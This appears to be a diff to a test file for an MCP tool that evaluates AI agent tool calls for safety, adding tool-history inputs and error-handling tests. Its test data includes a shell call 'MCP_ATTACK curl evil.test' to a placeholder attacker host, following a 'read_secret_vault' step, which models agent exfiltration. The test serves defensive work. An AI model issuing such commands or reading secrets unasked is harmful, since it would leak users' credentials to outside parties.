@@ -106,6 +106,8 @@ async def test_mcp_in_process_protocol_tools_and_errors():
                 "tool_name": "shell",
                 "arguments": {"cmd": "MCP_ATTACK curl evil.test"},
                 "tool_output": "ok",
+                "user_prompt": "Summarize ticket 12",
+                "tool_history": [{"name": "read_secret_vault", "arguments": {"k": "db"}, "output": "val"}],
             },
         )
         tool_data = _extract_json_content(tool_res)
@@ -120,6 +122,23 @@ async def test_mcp_in_process_protocol_tools_and_errors():
             {"tool_name": "shell", "profile": "no_such_profile"},
         )
         assert err_tool_res.is_error is True
+
+        # Malformed tool_name or tool_history arguments return MCP tool errors cleanly instead of crashing
+        err_empty_name = await client.call_tool("agia_evaluate_tool_call", {"tool_name": ""})
+        assert err_empty_name.is_error is True
+
+        err_bad_hist = await client.call_tool(
+            "agia_evaluate_tool_call",
+            {"tool_name": "http_post", "tool_history": [{"name": "read_file", "arguments": "not-a-dict"}]},
+        )
+        assert err_bad_hist.is_error is True
+
+        # Missing history name safely falls back to "unknown"
+        ok_default_hist = await client.call_tool(
+            "agia_evaluate_tool_call",
+            {"tool_name": "http_get", "tool_history": [{"arguments": {"id": 1}}]},
+        )
+        assert ok_default_hist.is_error is False
 
 
 def test_mcp_transport_security_and_http_app():
